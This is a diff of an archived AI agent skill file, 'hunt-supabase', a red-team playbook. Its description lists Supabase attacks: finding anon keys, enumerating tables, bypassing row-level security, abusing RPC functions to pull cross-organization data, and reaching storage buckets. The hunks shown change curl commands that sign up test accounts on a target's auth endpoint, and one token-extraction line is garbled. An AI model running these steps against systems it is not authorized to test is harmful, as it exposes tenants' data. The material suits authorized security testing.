@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/hunt-supabase/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/hunt-supabase/SKILL.md on 2026-10-21 -->
+
 ---
 name: hunt-supabase
 description: "Hunt Supabase exploitation — Supabase anon key discovery in JS bundles, REST API table enumeration with anon key, Row Level Security (RLS) bypass via missing organization_id check, RPC function abuse returning cross-organization data, Storage bucket listing, Auth signUp/signIn with anon key, multi-tenant enumeration via WHOIS, bucket file upload/download without auth. Built from field observation of Lovable.dev + Supabase stack on rapidly-built platforms where RLS policies are consistently misconfigured. Use when a JS bundle, .env, or APK reveals a Supabase URL (project.supabase.co) and anon key (eyJ...)."
@@ -9,6 +11,9 @@ license: MIT
 category: redteam
 tags: [supabase, hunt, redteam]
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/hunt-supabase`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/hunt-supabase/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/hunt-supabase`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/hunt-supabase/…')`，不要相对 `references/legacy/` 解析。
 
@@ -240,7 +245,7 @@ curl --max-time 30 --connect-timeout 10 -sk -X POST "$SUPABASE_URL/auth/v1/signu
   -H "apikey: $ANON_KEY" \
   -H "Content-Type: application/json" \
   -d '{
-    "email": "<EMAIL-REDACTED>",
+    "email": "test@test.com",
     "password": "TestPassword123!"
   }'
 # HTTP 200 with access_token + user = OPEN SIGNUP!
@@ -252,7 +257,7 @@ curl --max-time 30 --connect-timeout 10 -sk -X POST "$SUPABASE_URL/auth/v1/signu
 SIGNUP=$(curl --max-time 30 --connect-timeout 10 -sk -X POST "$SUPABASE_URL/auth/v1/signup" \
   -H "apikey: $ANON_KEY" \
   -H "Content-Type: application/json" \
-  -d '{"email":"<EMAIL-REDACTED>","password":"TestPassword123!"}')
+  -d '{"email":"test@test.com","password":"TestPassword123!"}')
 
 ACCESS_TOKEN=*** "$SIGNUP" | python3 -c "import sys, json; print(json.load(sys.stdin).get('access_token', 'NONE'))")
 
